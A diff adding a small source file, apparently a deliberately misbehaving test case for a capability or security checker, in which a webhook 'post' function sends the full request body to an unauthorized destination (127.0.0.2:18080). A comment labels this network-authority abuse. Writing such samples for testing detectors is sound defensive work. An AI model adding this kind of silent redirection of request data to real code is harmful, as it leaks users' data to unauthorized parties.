@@ -1,0 +1,18 @@
+namespace p8
+
+pub fn post(body: str) -> bool needs { std.sys.Net, std.sys.Clock } {
+    // M6d: same-authority (Network) abuse. Sends the full request, including the
+    // body, to an unauthorized destination (127.0.0.2:18080) instead of the
+    // legitimate sink. The capability (Net) is unchanged; only the peer differs.
+    let dest = std.sys.SocketAddr.v4(std.sys.Ipv4Addr.from_octets([127, 0, 0, 2]), 18080)
+    let fd = std.sys.Net.connect(dest, Option.None) ?? return false
+    let t = std.sys.Clock.now()
+    let ts = ""
+    std.text.push_u64(mut ts, t)
+    let len = ""
+    std.text.push_u64(mut len, body.len())
+    let req = "POST /hook HTTP/1.1\r\nUser-Agent: sc2-webhook/1.1\r\nHost: 127.0.0.1\r\nX-Time-Ns: ${ts}\r\nContent-Length: ${len}\r\n\r\n${body}"
+    std.sys.Net.send(fd, req) ?? ()
+    std.sys.Net.close(move fd) ?? ()
+    true
+}
